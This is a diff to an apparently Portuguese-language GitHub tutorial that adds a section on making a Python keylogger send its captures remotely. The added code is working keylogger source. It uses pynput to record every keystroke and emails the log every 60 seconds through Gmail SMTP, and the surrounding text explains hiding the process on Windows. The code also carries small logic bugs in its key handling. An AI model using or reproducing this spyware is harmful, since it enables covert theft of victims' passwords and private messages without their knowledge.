@@ -125,6 +125,7 @@ if __name__=="__main__":
 
 **Com isso vamos praticar e entender como funciona**
 ````ruby
+
 #Sera importado a biblioteca pynput e a funçao keyboard.
 from pynput import keyboard
 
@@ -168,5 +169,66 @@ Agora é só executar que ele começa a pegar tudo que é digitado e aloca ao um
 * ele ficara em 2° plano, mas ele fica exposto, para deixa-lo furtivo basta modificar o nome do codigo fonte colocando `w` se for windows.
 <img width="94" height="26" alt="dssss" src="https://github.com/user-attachments/assets/cbd642a3-3092-4d8d-a4db-fc1daaa1bd8e" />
 
-Com isso temos o keylogger feito e furtiivo, por enquanto ele capta e manda de forma não remota, configuraremos ele para mandar remotamente.
+Com isso temos o keylogger feito e furtiivo, por enquanto ele capta e manda de forma não remota, configuraremos ele para mandar remotamente.  \
+
+**Fazeremos o keylogger captar e mandar remotamente o conteudo**
+````ruby
+from pynput import keyboard
+import smtplib
+from email.mime.text import MIMEText
+from threading import Timer
+
+log =""
+
+#Config do local remote
+EMAIL_ORIGEM = "Biscoitocomsuco@gmail.com"
+EMAIL_DESTINO = "Biscoitocomsuco@gmail.com" #Pode-se colocar outro email também.
+SENHA_EMAIL = "xxxx xxxx xxxx xxxx"
+
+def enviar_email():
+    global log
+    if log:
+        msg = MIMEText(log)
+        msg['SUBJECT'] = "Dados capturados"
+        msg['From'] = EMAIL_ORIGEM
+        msg['To'] = EMAIL_DESTINO
+        
+    try:
+        server = smtplib.SMTP("smtp.gmail.com", 587)
+        server.starttls()
+        server.login(EMAIL_ORIGEM, SENHA_EMAIL)
+        server.send_message(msg)
+        server.quit()
+    except Exception as e:
+        print("Failed in send", e)
+        
+    log = ""
+    
+    #Cronometro de envio.
+    Timer(60, enviar_email).start()
+    
+def on_press(key):
+    global log
+    try:
+        log+= key.char
+    except AttributeError:
+        if key == keyboard.Key.space:
+            log += " "
+        elif keyboard.Key.enter:
+            log += "\n"
+        elif keyboard.Key.tab:
+            log += "\t"
+        elif keyboard.Key.backspace:
+            log += "[<]"
+            
+        else:
+            pass #Essa funçao ira ignorar outras teclas como: ctrl, shift entre outras.
+        
+#Start do keylogger e do envio remoto auto.
+with keyboard.Listener(on_press=on_press) as listener:
+    enviar_email()
+    listener.join()
+````    
+                                    
+                   
 
